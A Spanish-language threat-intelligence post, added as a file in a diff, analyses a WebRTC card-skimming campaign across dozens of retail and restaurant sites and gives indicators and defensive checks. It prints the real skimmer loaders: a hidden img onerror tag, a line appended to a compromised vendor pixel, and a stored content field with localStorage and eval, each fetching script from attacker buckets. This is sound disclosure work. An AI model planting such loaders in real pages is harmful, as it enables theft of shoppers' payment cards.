@@ -1,0 +1,139 @@
+---
+title: "BrandStatic: un kit de skimming por WebRTC, muchas vías de entrada"
+slug: "brandstatic-webrtc-skimmer-campaign"
+date: 2026-12-07
+description: "El skimmer por WebRTC que InfoHawk notificó antes del Black Friday llegó a 28 sitios más, 33 en total, a través de un píxel de marketing comprometido y de cargadores ocultos en el contenido almacenado de las páginas. Indicadores, cronología y qué revisar."
+categories: ["threat-intel"]
+tags: ["e-skimming", "magecart", "webrtc", "supply-chain", "threat-intel", "indicators"]
+author: "PCI Oasis research"
+ShowToc: true
+TocOpen: true
+---
+<div class="impact-counter" style="border:2px solid #c0392b;border-radius:8px;padding:1rem 1.25rem;margin:0 0 1.5rem;text-align:center">
+<div style="font-size:3rem;font-weight:700;line-height:1;color:#c0392b">33</div>
+<div style="font-size:1.1rem;font-weight:600;margin-top:.25rem">sitios afectados</div>
+<div style="font-size:.9rem;margin-top:.5rem"><strong>5</strong> notificados por InfoHawk · <strong>28</strong> más encontrados por PCI Oasis · <strong>3</strong> más sospechosos solo por los nombres de buckets y servidores</div>
+<div style="font-size:.8rem;opacity:.75;margin-top:.35rem">A 7 de diciembre de 2026. 118 sitios incluían el píxel del proveedor comprometido en noviembre y diciembre; los 11 que confirmamos están incluidos en la cifra anterior.</div>
+</div>
+
+## Resumen
+
+Llamamos a esta campaña **BrandStatic** por su huella más constante: el cargador se sirve desde buckets de Amazon S3 con el nombre de una marca objetivo, `<brand>-static`. La correspondencia no es de un bucket por sitio. Los sitios alcanzados a través de un proveedor compartido cargan el bucket de esa vía: los 11 sitios afectados por el píxel comprometido cargaban `lascanas-static`.
+
+El 27 de noviembre de 2026, InfoHawk informó de un skimmer de tarjetas que se ejecutó en las páginas de pago de cinco comercios minoristas la semana anterior al Black Friday: Lascana, Samsonite, American Tourister, Revolve y FWRD. Envía los datos robados a través de un canal de datos WebRTC en lugar de una solicitud web convencional. Los sitios afectados lo eliminaron el 24 y el 25 de noviembre.
+
+Mientras investigábamos la página de pago de un cliente, encontramos el mismo kit en más sitios, por más vías de entrada y durante un periodo más largo:
+
+- **28 sitios más.** 11 se alcanzaron a través de un único píxel de marketing comprometido. 8 marcas de restaurantes lo tenían en el contenido de página almacenado en su portal de pedidos. Un servicio de suscripción lo tenía en sus propias páginas en sus 8 sitios por país, y una marca de suplementos lo tenía en el head de su página. Otros dos buckets de S3 usaban un nombre de archivo distinto y no pudimos determinar qué sitios los cargaban.
+- **Entre 36 y 60 horas, aproximadamente, de compromiso del proveedor.** El píxel de Quorum se modificó entre el 22 y el 24 de noviembre. Todos los sitios que incluían el píxel en ese intervalo cargaron el cargador, no solo Lascana.
+- **El cargador se oculta en el contenido, no en el código.** En al menos dos sitios era una etiqueta `<img onerror>` oculta almacenada en un campo de texto: una etiqueta de número de tarjeta y el contenido de página almacenado en un portal de pedidos de restaurantes. Cualquier página que muestre ese campo lo ejecuta. Una revisión de código o una comprobación de integridad de archivos del JavaScript propio del sitio no encuentra nada.
+- **La infraestructura sigue activa.** A 7 de diciembre, el DNS comodín del servidor de comando sigue resolviendo a 134.122.208.181 (ya incluida en la lista de indicadores de Report URI) y a 134.122.208.174 (no publicada anteriormente).
+
+## Lo que ya era público
+
+El informe de InfoHawk (reproducido por varios medios) describía:
+
+- los nombres de archivo del cargador `gtage.js` e `Insds.js`, servidos desde buckets de Amazon S3 con el nombre `<brand>-static`;
+- el host de retransmisión `northbridgeads.com`, con las rutas `/_cf/ice` y `/_cf/rel`;
+- el canal de datos WebRTC a través del relay TURN de Cloudflare;
+- el ataque dirigido a páginas de pago con tamaño de móvil;
+- tres vías de inyección: un píxel de Quorum modificado (Lascana), un ajuste editado del consentimiento de cookies de Seers (Samsonite y American Tourister) y un archivo en la propia CDN de Revolve (Revolve y FWRD).
+
+Todo lo que sigue es nuevo o confirma esa información con pruebas de primera mano.
+
+## Cómo lo encontramos
+
+La página de pago de un cliente, servida por su propia aplicación ASP.NET, contenía esta etiqueta dentro de la etiqueta "Card Number", en sus ocho sitios por idioma:
+
+```html
+<img src=x style='display:none' onerror="(function(){try{if(window.__m){return}window.__m=1;
+  var s=document.createElement('script');s.src='https://<brand>-static.s3.amazonaws.com/gtage.js';
+  s.async=true;document.body.appendChild(s)}catch(e){}})()">
+```
+
+El patrón es una imagen rota y oculta cuyo manejador de errores inyecta un script, protegido para ejecutarse una sola vez, con un nombre de archivo que imita el `gtag.js` de Google. Cuando lo examinamos, AWS ya había deshabilitado el bucket (`AllAccessDisabled`). Después buscamos en los escaneos públicos de urlscan.io el nombre de archivo, el patrón de bucket, el dominio del servidor de comando y sus direcciones IP, y los hashes de la carga útil.
+
+## Cuatro vías de entrada
+
+| Vía | Sitios | Fechas observadas | Cargador |
+|---|---|---|---|
+| Píxel de proveedor modificado (`qscripts.s3.amazonaws.com/pscript.js`, Quorum) | 11: marcas de artículos para el hogar, colchones y ropa de cama, una empresa de servicios públicos, un concesionario de autocaravanas, suelos, odontología, limpieza y pequeñas tiendas | 23–24 nov | `lascanas-static/gtage.js` |
+| Contenido de página almacenado en un portal de pedidos de restaurantes | 8 marcas de restaurantes | 30 nov – 7 dic | `<brand>-static/gtage.js`, mediante `<img onerror>` + `localStorage` + `eval` |
+| Texto en la propia página del comercio generada en el servidor (etiqueta del número de tarjeta, ASP.NET) | 1 servicio de suscripción (8 sitios por país) | 22 nov – 6 dic en nuestros escaneos | `<brand>-static/gtage.js`, mediante `<img onerror>` |
+| Etiqueta script en el head de la página (área "HTML head" del panel de administración de Magento 2, por su posición) | 1 marca de suplementos | 22 nov | `<brand>-static/gtage.js` (servido vacío: no inscrito) |
+| Un script de marketing propio en la CDN del comercio (ya notificado) | Revolve / FWRD | 21 nov | `fwrd-static/gtage.js` |
+
+En otros dos buckets se escaneó un nombre de archivo anterior, `infoca.js`, el 20 y el 21 de noviembre. Ambos ya estaban bloqueados y ningún escaneo muestra qué páginas los cargaban. Sus nombres, al igual que dos de los subdominios del servidor de comando, sugieren otros objetivos, pero eso se basa únicamente en los nombres.
+
+### El intervalo del proveedor
+
+urlscan conserva los bytes de cada script que registra, por lo que pudimos fechar las versiones del píxel:
+
+| Versión | Tamaño | SHA-256 (prefijo) | Observado |
+|---|---|---|---|
+| Limpia | 3,808 B | `e524521ead7a` | hasta el 22 nov 11:17 UTC |
+| **Modificada** (una línea agregada al final) | 4,010 B | `ac234b0b1b6c` | **23 nov 04:47 – 24 nov 16:51 UTC** |
+| Limpia | 3,809 B | `5a65040df44d` | desde el 24 nov 23:01 UTC |
+
+La línea agregada:
+
+```js
+;(function(){try{var s=document.createElement("script");
+  s.src="https://lascanas-static.s3.amazonaws.com/gtage.js";s.async=true;
+  (document.head||document.documentElement).appendChild(s);}catch(e){}})();
+```
+
+En noviembre y diciembre, urlscan detectó 118 sitios que incluían este píxel. Cualquiera de ellos que sirviera páginas durante ese intervalo cargó el cargador, tanto si llegó a ejecutarse en su página de pago como si no. Si usa el píxel de Quorum, revise sus propios registros y grabaciones de sesión del 22 al 24 de noviembre.
+
+### Contenido, no código
+
+Dos de las inyecciones directas son el mismo truco en lugares distintos. En el sitio de la cadena de restaurantes, el portal de pedidos devolvía esto como contenido de página almacenado:
+
+```json
+"content": "<img src=x style='display:none' onerror=\"localStorage.x='var s=document.createElement(\\'script\\');s.src=\\'https://<brand>-static.s3.amazonaws.com/gtage.js\\';document.head.appendChild(s);window.__qa_<brand>=1;';eval(localStorage.x)\">"
+```
+
+La aplicación de una sola página mostraba ese campo como HTML. En el servicio de suscripción, la misma etiqueta estaba en el texto traducido de una etiqueta de formulario. Los archivos JavaScript de ninguno de los dos sitios cambiaron. Quien hizo esto podía escribir en un campo de contenido o de configuración. Desde fuera no podemos saber cómo. Una cuenta de administración o de integración, una clave de API, el back office de un proveedor o un fallo de la aplicación, como un control de acceso defectuoso o una inyección en el componente que almacena ese campo, dejarían el mismo rastro. Las víctimas usan tecnologías distintas (IIS/ASP.NET, una aplicación React en S3 y CloudFront, Magento detrás de Cloudflare, nginx), por lo que es poco probable que compartan una misma vulnerabilidad de servidor. Las cuentas comprometidas son un hilo común plausible, pero el acceso inicial no está confirmado hasta que los registros de auditoría de los propietarios de los sitios muestren qué cuenta o proceso escribió el campo.
+
+## La carga útil
+
+Recuperamos dos compilaciones de la carga útil (payload), de unos 41 KB cada una. Son compilaciones específicas por víctima de un mismo kit que se denomina a sí mismo `quickfetch` y expone la variable global `KghRtc`.
+
+- **Por etapas y cifrada.** El cargador no contiene código de skimming. Obtiene un "catálogo" de `<label>.northbridgeads.com/api/v1/connect`, cifrado con AES-GCM con una clave derivada mediante PBKDF2, y lo coteja con un digest fijado en la compilación antes de ejecutarlo en la página.
+- **Objetivos por víctima.** Cada compilación incluye una lista de hosts y rutas de página. Una compilación para comercio minorista solo se ejecuta en `/fw/PaymentOptions.jsp` y su equivalente móvil, y solo en pantallas estrechas o táctiles. La compilación para restaurantes se ejecuta en todos los dispositivos. Los sitios no inscritos reciben `{available:false}`, que es lo que contenía el `gtage.js` vacío de una de las víctimas.
+- **Exfiltración por WebRTC.** `/_cf/ice` devuelve credenciales de relay (TURN) y `/_cf/rel` intercambia la oferta. Después, los datos salen por un canal de datos. La directiva CSP `connect-src` sí controla las dos solicitudes de arranque, por lo que una lista de permitidos estricta en las páginas de pago detiene el kit antes de que se abra WebRTC. Nada en la CSP controla de forma fiable el propio canal de datos.
+
+## Infraestructura
+
+- `northbridgeads.com`: DNS en dnsowl.com (NameSilo). `*.northbridgeads.com` es un CNAME comodín a `qj9whquw.mkgji2sf.kunlun999.cc`.
+- Ese host resuelve a **134.122.208.181** y **134.122.208.174**, todavía activas el 7 de diciembre.
+- Subdominios del servidor de comando observados en escaneos públicos: `fwrd` y otros tres, cada uno con el nombre de su objetivo.
+- Buckets de S3: `lascanas-static` y `fwrd-static` (ambos ya públicos), además de alrededor de una docena de buckets por víctima, cuyos nombres figuran en el feed de indicadores que hemos compartido con las partes afectadas. A 7 de diciembre, AWS ha deshabilitado la mayoría.
+
+## Indicadores
+
+```
+Domains   northbridgeads.com, *.northbridgeads.com, kunlun999.cc
+IPs       134.122.208.181, 134.122.208.174
+URLs      https://<brand>-static.s3.amazonaws.com/gtage.js
+          https://<brand>-static.s3.amazonaws.com/infoca.js
+          https://<brand>-static.s3.amazonaws.com/Insds.js   (per InfoHawk)
+Paths     /api/v1/connect, /_cf/ice, /_cf/rel
+Strings   KghRtc, quickfetch, window.__m, window.__qa_*, localStorage.x
+          <img src=x style='display:none' onerror=
+SHA-256   ac234b0b1b6ceb6da6270b228685af4ec16a98d118a972b15402ca9e6fb99213  (modified pscript.js)
+          b98c316780a5d813f89650ec469f457e7dbdb49d796e892c0f150df0eb380c1f  (payload build, restaurant)
+          54611e8f821d2e8ef169ac360ae124e238b4025777eb7308e8bc48ddfa933702  (payload build, retail)
+```
+
+## Qué revisar
+
+1. **Busque en el HTML renderizado, no solo en el código fuente.** Busque en el HTML `onerror=` y `-static.s3.amazonaws.com`, incluido el texto que procede de un CMS, de archivos de traducción, de un gestor de etiquetas, de la configuración del banner de consentimiento y de las API de configuración de sus proveedores.
+2. **Revise los intervalos de cambios de sus proveedores.** Si usa el píxel de Quorum, considere el periodo del 22 al 24 de noviembre como un intervalo de exposición y revíselo con su proveedor de pagos.
+3. **Defina una lista de permitidos en `connect-src` en las páginas de pago.** Bloquea el arranque de este kit. Agregue `script-src` sin `'unsafe-inline'` para impedir los manejadores `onerror` en línea.
+4. **Averigüe quién escribió el campo y, después, rote las credenciales.** Consulte el registro de auditoría o el historial del almacén de contenido para identificar la cuenta o el proceso que modificó por última vez el texto afectado. Rote las credenciales y active la MFA en todas las cuentas que puedan editar contenido de página, etiquetas o la configuración de etiquetas, no solo en las credenciales de despliegue de código. Si ninguna cuenta explica el cambio, busque un fallo de la aplicación en el componente que almacena ese contenido.
+5. **Pruebe del mismo modo en que apunta el atacante.** Use un navegador con tamaño de teléfono y pantalla táctil en el paso de pago real. Los escaneos de escritorio de la página de inicio no detectan este kit.
+
+## Créditos y divulgación
+
+Las cinco primeras víctimas, el host de retransmisión y la técnica WebRTC fueron notificados por InfoHawk el 27 de noviembre de 2026. El 7 de diciembre de 2026 notificamos a todas las demás partes que descubrimos y compartimos los indicadores con ellas.
